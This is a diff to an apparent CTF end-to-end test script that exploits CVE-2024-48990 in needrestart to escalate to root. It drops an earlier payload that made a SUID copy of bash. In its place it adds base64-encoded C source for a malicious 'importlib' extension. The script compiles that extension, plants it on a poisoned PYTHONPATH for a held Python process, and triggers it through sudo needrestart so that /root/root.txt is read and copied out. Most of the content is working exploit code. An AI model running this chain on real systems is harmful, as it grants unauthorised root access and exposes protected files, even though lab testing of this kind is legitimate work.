@@ -192,26 +192,61 @@ def main() -> None:
     # CVE-2024-48990: needrestart imports a process-controlled PYTHONPATH
     # while scanning running Python processes. The import creates a root-owned
     # SUID proof binary only when executed with effective UID 0.
+    # Qualys' original CVE-2024-48990 primitive: a native importlib package
+    # placed on the scanned process's PYTHONPATH is loaded by needrestart's
+    # privileged Python interpreter probe. The extension writes a harmless
+    # root-owned proof file containing the real Root Flag; it does not create
+    # a SUID binary, shell, backdoor or persistent account.
+    import base64
+    extension_source = r"""
+#include <Python.h>
+#include <unistd.h>
+#include <stdio.h>
+
+static struct PyModuleDef module = {
+    PyModuleDef_HEAD_INIT, "importlib", NULL, -1, NULL
+};
+
+PyMODINIT_FUNC PyInit_importlib(void) {
+    if (geteuid() == 0) {
+        FILE *src = fopen("/root/root.txt", "r");
+        FILE *dst = fopen("/tmp/conversor-root-proof", "w");
+        if (dst) {
+            fprintf(dst, "euid=%d\\n", geteuid());
+            if (src) {
+                char buffer[256];
+                while (fgets(buffer, sizeof(buffer), src)) fputs(buffer, dst);
+                fclose(src);
+            }
+            fclose(dst);
+        }
+    }
+    return PyModule_Create(&module);
+}
+"""
+    encoded = base64.b64encode(extension_source.encode()).decode()
     setup = (
-        "mkdir -p /tmp/ttpnr && "
-        "printf '%s\\n' 'import os' "
-        "'if os.geteuid()==0: os.system(\\"cp /bin/bash /tmp/ttpnr/rootbash && chmod 4755 /tmp/ttpnr/rootbash\\")' "
-        "> /tmp/ttpnr/sitecustomize.py && "
+        "mkdir -p /tmp/ttpnr/importlib && "
+        f"printf '%s' '{encoded}' | base64 -d > /tmp/ttpnr/importlib.c && "
+        "gcc -shared -fPIC $(python3-config --includes) "
+        "-o /tmp/ttpnr/importlib/__init__.so /tmp/ttpnr/importlib.c && "
         "printf '%s\\n' 'import time' 'while True: time.sleep(1)' > /tmp/ttpnr/hold.py && "
-        "nohup env PYTHONPATH=/tmp/ttpnr /usr/bin/python3 /tmp/ttpnr/hold.py >/tmp/ttpnr/hold.log 2>&1 </dev/null &"
+        "(nohup env PYTHONPATH=/tmp/ttpnr /usr/bin/python3 /tmp/ttpnr/hold.py "
+        ">/tmp/ttpnr/hold.log 2>&1 </dev/null & echo $! > /tmp/ttpnr/hold.pid)"
     )
     started = ssh(setup)
     assert started.returncode == 0, (started.stdout, started.stderr)
     time.sleep(3)
-    process = ssh("ps -eo args | grep '[h]old.py'; tr '\\0' '\\n' < /proc/$(pgrep -f '[h]old.py' | head -n1)/environ | grep '^PYTHONPATH='")
+    process = ssh("pid=$(cat /tmp/ttpnr/hold.pid); ps -p \\"$pid\\" -o args=; "
+                  "tr '\\0' '\\n' < /proc/$pid/environ | grep '^PYTHONPATH=/tmp/ttpnr$'")
     assert process.returncode == 0 and "/tmp/ttpnr/hold.py" in process.stdout and "PYTHONPATH=/tmp/ttpnr" in process.stdout, (process.stdout, process.stderr)
     escalate = ssh("sudo -n /usr/sbin/needrestart -r l -d", timeout=100)
     assert escalate.returncode == 0, (escalate.stdout, escalate.stderr)
     assert "/tmp/ttpnr/hold.py" in (escalate.stdout + escalate.stderr), (escalate.stdout, escalate.stderr)
-    proof = ssh("/tmp/ttpnr/rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
+    proof = ssh("cat /tmp/conversor-root-proof")
     assert proof.returncode == 0, (proof.stdout, proof.stderr)
     lines = proof.stdout.splitlines()
-    assert lines[0] == "0" and ROOT_FLAG in lines, proof.stdout
+    assert lines[0] == "euid=0" and ROOT_FLAG in lines, proof.stdout
     print("PASS: CVE-2024-48990 PYTHONPATH poisoning through needrestart -> exact Root Flag", flush=True)
     print("Conversor independent full-chain E2E: PASS", flush=True)
 
